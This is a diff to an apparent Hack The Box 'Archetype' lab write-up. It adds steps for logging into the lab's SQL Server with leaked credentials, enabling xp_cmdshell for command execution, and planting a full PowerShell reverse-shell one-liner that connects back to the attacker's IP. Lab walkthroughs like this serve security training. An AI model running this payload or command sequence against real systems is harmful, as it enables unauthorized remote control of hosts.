@@ -1,4 +1,4 @@
-### Welcome to my HTB: Archetype Writeup
+# Welcome to my HTB: Archetype Writeup
 
 ***
 
@@ -35,8 +35,54 @@ to download it use the command: get prod.dtsConfig
 
 within this file we get some nice passwords and a user account in plain text
 
+**SAVE THE PASSWORD**
+
 ***
 
-Step 3: Foothold
+## Step 3: Foothold
+
+We see that the file from before holds We see that it contains a SQL connection string, containing credentials for the local Windows user **ARCHETYPE\sql_svc.**
+
+Now we are going to try and connect to the sql server using a special program called mssqlclient.py by Impacket
+
+### to download the file we are going clone the repository
+
+`git clone https://github.com/SecureAuthCorp/impacket.git`
+
+once downloaded you **have to** cd into **impacket/examples**
+
+## Connecting to the SQL Server
+
+use the command mssqlclient.py ARCHETYPE/sql_svc@10.10.10.27
+
+It will ask you for a password, input what you found before.
+
+We can use the **IS_SRVROLEMEMBER ** function to reveal whether the current SQL user has sysadmin (highest level) privileges on the SQL Server. This is successful, and we do indeed have sysadmin privileges.
+
+This will allow us to enable xp_cmdshell and gain Remote Code Execution RCE on the host. Let's attempt this, by inputting the commands below.
+
+`EXEC sp_configure 'Show Advanced Options', 1;`
+
+`reconfigure;`
+
+`sp_configure;`
+
+`EXEC sp_configure 'xp_cmdshell', 1`
+
+`reconfigure;`
+
+`xp_cmdshell "whoami"`
+
+## Step 4: Reverse Shell Time
+
+We need to create our payload for the shell that we will plant on the server through the SQL server.
+
+lets create a file called shell.ps1 (you can do `touch shell.ps1` then edit it)
+
+in the file type:
+
+`$client = New-Object System.Net.Sockets.TCPClient("10.10.14.3",443);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + "# ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()`
+ 
+However, it is important to change the ip in the beginning with your current vpn ip. (ifconfig and look for a tun adapter)
 
 
